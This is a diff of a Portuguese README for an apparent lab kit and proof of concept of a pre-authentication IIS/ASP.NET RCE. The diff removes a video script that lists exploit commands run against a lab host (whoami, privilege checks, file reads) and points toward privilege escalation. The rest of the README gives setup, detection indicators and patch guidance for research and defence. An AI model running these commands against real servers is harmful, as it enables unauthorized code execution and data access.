@@ -1,4 +1,4 @@
-# NemesIIS (CVE-2026-142748) — kit de laboratório e vídeo
+# NemesIIS (CVE-2026-142748) — kit de laboratório
 
 > Lab reprodutível e PoC para o **RCE pré-autenticação** do IIS + ASP.NET
 > Framework (CVE-2026-142748): um único `GET` encadeia traversal legado,
@@ -16,8 +16,8 @@
 
 </div>
 
-PoC e roteiro para reproduzir, em um lab isolado, o RCE pré-autenticação do
-IIS + ASP.NET Framework corrigido pela Microsoft em **08/12/2026**.
+PoC para reproduzir, em um lab isolado, o RCE pré-autenticação do IIS +
+ASP.NET Framework corrigido pela Microsoft em **08/12/2026**.
 
 > **Use somente em VMs/sistemas que você possui ou tem autorização escrita.**
 > O kit foi desenhado para um lab offline (Kali → Windows). Não exponha a VM na
@@ -95,7 +95,7 @@ Recomendações:
   VMs. NAT separado costuma impedir o Kali de alcançar o Windows.
 - Tire um **snapshot limpo** da VM Windows antes de instalar qualquer update.
 - Se possível, instale o Windows a partir de uma ISO anterior a dezembro/2026 e
-  **não** deixe o Windows Update rodar antes da gravação.
+  **não** deixe o Windows Update rodar antes de preparar o alvo.
 
 ---
 
@@ -156,8 +156,8 @@ WinSxS é texto e tem dependências (`WebAdminNoButtonRow.master`,
 ele era DCS e compilava sozinho.
 
 Se o script mostrar **“patch INSTALADO”**, o alvo vai responder `400 Bad Request`.
-Para gravar o “antes”, use um snapshot/VM sem a atualização cumulativa de
-dezembro/2026. O `400` também rende um ótimo trecho de “depois do patch”.
+Para reproduzir o “antes”, use um snapshot/VM sem a atualização cumulativa de
+dezembro/2026. O `400` serve como prova de “depois do patch”.
 
 ### 3.2 Não crie `web.config` com `targetFramework` novo
 
@@ -303,7 +303,7 @@ python3 nemesiis.py --target http://192.168.56.20 --check --dry-run
 ```
 
 Copie a linha `GET ... HTTP/1.1` + headers para o Burp Repeater. O Burp manda os
-bytes como estão; é uma boa cena para o vídeo. Não use “Normalize path”.
+bytes como estão. Não use “Normalize path”.
 
 ### 5.5 Demo guiada (com pausas)
 
@@ -315,161 +315,7 @@ WINSXS=amd64_netfx4-... ./demo.sh http://192.168.56.20
 
 ---
 
-## 6. Roteiro de vídeo (5–7 min)
-
-### 6.1 Antes de gravar
-
-- [ ] VM Windows em snapshot **sem** o patch de dezembro/2026.
-- [ ] Windows Update pausado/desconectado; nada de atualizar no meio da gravação.
-- [ ] `setup_windows.ps1` já executado; site respondendo em `http://IP/`.
-- [ ] Kali e Windows na mesma rede host-only; `ping` e `curl -I` OK.
-- [ ] Fonte do terminal aumentada; IPs de lab visíveis (não use IPs reais de terceiros).
-- [ ] Overlay/disclaimer: “Lab isolado. Teste apenas em sistemas autorizados.”
-- [ ] Grave também um clipe do alvo **depois** do patch (ou de uma segunda VM
-      atualizada) para o contraste final.
-
-### 6.2 Estrutura sugerida
-
-| Tempo | Cena | Fala/ação |
-|---|---|---|
-| 0:00 | Cold open | Tela do IIS padrão + “Um único GET, sem login, executa código neste IIS.” |
-| 0:10 | Contexto | CVE-2026-142748, CVSS 9.8, corrigida em 08/12/2026, exploração in-the-wild. |
-| 0:40 | Lab | Mostre o diagrama Kali → Windows e diga que é VM isolada. |
-| 1:00 | Alvo | `curl -I` no Windows; mostre `Microsoft-IIS/10.0`. |
-| 1:15 | Patch | `System.Web.dll` antes do patch; explique que isso é o “antes”. |
-| 1:40 | Check | `python3 nemesiis.py --check` → `NEMESIIS-RCE:...` + header. |
-| 2:20 | Prova | Explique por que não é reflexão: o header tem nonce aleatório e o body traz o hostname. |
-| 2:40 | Exec | `--cmd whoami` → `iis apppool\defaultapppool`. |
-| 3:10 | Privesc | `--cmd "cmd /c whoami /priv"` → destaque `SeImpersonatePrivilege` habilitado. |
-| 3:50 | Impacto | `dir C:\inetpub\wwwroot` e leitura de arquivos do app. |
-| 4:20 | Como funciona | Explique os 3 gadgets com 3 cards na tela (traversal, cookieless, VB). |
-| 5:30 | Patch | Rode o mesmo `--check` na VM atualizada → `400 Bad Request`. |
-| 6:00 | Defesa | Patch, `targetFramework` ≥ 4.6.2, logs/WAF, revisão de IIS exposto. |
-| 6:40 | Fechamento | “Se você tem IIS exposto, patch ontem. Lab autorizado, não faça em terceiros.” |
-
-### 6.3 Falas prontas (PT-BR)
-
-**Cold open**
-> “Isso é um IIS padrão, recém-instalado. Sem login, sem application custom,
-> sem clique de vítima. Uma requisição GET e o servidor executa código.”
-
-**Contexto**
-> “É o CVE-2026-142748, o NemesIIS. CVSS 9.8. A Microsoft corrigiu em 8 de
-> dezembro de 2026, e já houve tentativa de exploração in-the-wild no dia
-> seguinte. O bug não está no IIS em si: está no .NET Framework, no compilador
-> do ASP.NET.”
-
-**Check**
-> “Esse é o modo verificação: ele injeta VB.NET que só escreve um marcador e um
-> header com nonce aleatório. Se voltar `NEMESIIS-RCE` com o hostname, o código
-> rodou de verdade — não é eco da URL.”
-
-**Exec**
-> “Agora em vez de um marcador, eu peço `whoami`. O comando roda dentro do
-> `w3wp.exe`, com a identidade do app pool. Por padrão, `DefaultAppPool`.”
-
-**Privesc**
-> “`whoami /priv`. Olha o `SeImpersonatePrivilege` habilitado. Isso não é
-> SYSTEM, mas é o ponto de partida clássico para escalar privilégio em IIS.”
-
-**Patch**
-> “Mesma requisição, agora no servidor atualizado. `400 Bad Request`. O update
-> de dezembro fecha a cadeia na origem: o caminho com `...` não é mais
-> interpretado.”
-
-**Defesa**
-> “Se você administra IIS: aplique o update de dezembro de 2026, reinicie,
-> confira a versão do `System.Web.dll`, e revise logs do período em que o
-> servidor ficou exposto. Procure `WinSxS`, `aspnet_webadmin`, `/(X(` e
-> `%E2%80%9D`/`%E2%80%A8` em uma mesma URL.”
-
-### 6.4 Thumbnail / título (sugestões)
-
-- “IIS 0-day: 1 request = RCE (CVE-2026-142748)”
-- “NemesIIS: o bug de IIS que roda código sem login”
-- “IIS padrão + ASP.NET = RCE? Testei no lab”
-
-Evite prometer “qualquer IIS do mundo”: a falha depende de ASP.NET Framework
-com path handling legado. O vídeo fica mais forte e mais honesto explicando
-isso.
-
-### 6.5 Comandos na tela (cola para a gravação)
-
-Troque `192.168.17.75` pelo IP da sua VM Windows. Tudo abaixo é para ser
-digitado **ao vivo**, na ordem.
-
-**Windows — antes de gravar (PowerShell como Administrador):**
-
-```powershell
-# se ainda não rodou o setup
-Set-ExecutionPolicy Bypass -Scope Process -Force
-.\setup_windows.ps1
-
-# conferências rápidas
-hostname
-(Get-Item C:\Windows\Microsoft.NET\Framework64\v4.0.30319\System.Web.dll).VersionInfo.FileVersion
-Test-Path C:\poc\carrier.aspx
-curl.exe -I http://localhost/
-Get-NetIPAddress -AddressFamily IPv4 |
-    Where-Object { $_.IPAddress -notlike '127.*' -and $_.IPAddress -notlike '169.254.*' }
-```
-
-**Windows — cena de abertura (mostrar o alvo na tela):**
-
-```powershell
-hostname
-(Get-Item C:\Windows\Microsoft.NET\Framework64\v4.0.30319\System.Web.dll).VersionInfo.FileVersion
-Test-Path C:\poc\carrier.aspx
-curl.exe -I http://localhost/
-```
-
-**Kali — checagens de rede (antes do exploit):**
-
-```bash
-cd /home/kali/pentest/nemesiis
-ip -br a
-ping -c 3 192.168.17.75
-curl -I http://192.168.17.75/
-```
-
-**Kali — exploit, na ordem da gravação:**
-
-```bash
-# cena 1: prova de execução (marcador + header com nonce)
-python3 nemesiis.py --target http://192.168.17.75 --check
-
-# cena 2: identidade do processo
-python3 nemesiis.py --target http://192.168.17.75 --cmd whoami
-
-# cena 3: host e versão do Windows
-python3 nemesiis.py --target http://192.168.17.75 --cmd "cmd /c hostname & ver"
-
-# cena 4: privilégios (destaque SeImpersonatePrivilege)
-python3 nemesiis.py --target http://192.168.17.75 --cmd "cmd /c whoami /priv"
-
-# cena 5: leitura de arquivos do site
-python3 nemesiis.py --target http://192.168.17.75 --cmd "cmd /c dir C:\inetpub\wwwroot"
-
-# cena 6 (opcional): ler um arquivo
-python3 nemesiis.py --target http://192.168.17.75 --cmd "cmd /c type C:\inetpub\wwwroot\iisstart.htm"
-```
-
-**Cena do patch (segunda VM já atualizada):**
-
-```bash
-python3 nemesiis.py --target http://192.168.56.30 --check
-# esperado: HTTP/1.1 400 Bad Request
-```
-
-**Modo automático (pausa entre as cenas):**
-
-```bash
-./demo.sh http://192.168.17.75
-```
-
----
-
-## 7. Troubleshooting
+## 6. Troubleshooting
 
 | Sintoma | Causa provável | O que fazer |
 |---|---|---|
@@ -488,7 +334,7 @@ python3 nemesiis.py --target http://192.168.56.30 --check
 
 ---
 
-## 8. Detecção e mitigação (para o bloco de defesa)
+## 7. Detecção e mitigação
 
 ### Correção
 
@@ -533,22 +379,21 @@ requisições para `aspnet_webadmin`. Preserve os logs antes de aplicar o patch.
 
 ---
 
-## 9. Arquivos do kit
+## 8. Arquivos do kit
 
 | Arquivo | Para quê |
 |---|---|
 | `nemesiis.py` | PoC unificado: `--check` (marcador) e `--cmd` (executa e reflete stdout). |
 | `setup_windows.ps1` | Prepara IIS/ASP.NET, firewall, cria o carrier do lab e checa o patch. |
-| `demo.sh` | Sequência de comandos com pausas para gravar. |
-| `README.md` | Este guia + roteiro. |
+| `demo.sh` | Demo guiada: executa `--check` e `--cmd` em sequência, com pausas. |
+| `README.md` | Este guia (pesquisa, lab e uso do PoC). |
 | `poc_dinosn.py`, `poc_rce.py` | PoCs públicos originais, mantidos para referência. |
 
 ---
 
-## 10. Aviso
+## 9. Aviso
 
 Este material é educacional e foi escrito para um laboratório isolado. A
 exploração de sistemas sem autorização é crime na maioria das jurisdições
 (incluindo o Brasil, Lei 12.737/2012). Use apenas em VMs suas, com snapshot e
-rede isolada. Se for publicar o vídeo, deixe claro que o alvo é um lab e que a
-falha já foi corrigida.
+rede isolada. A falha já foi corrigida pela Microsoft em 08/12/2026.
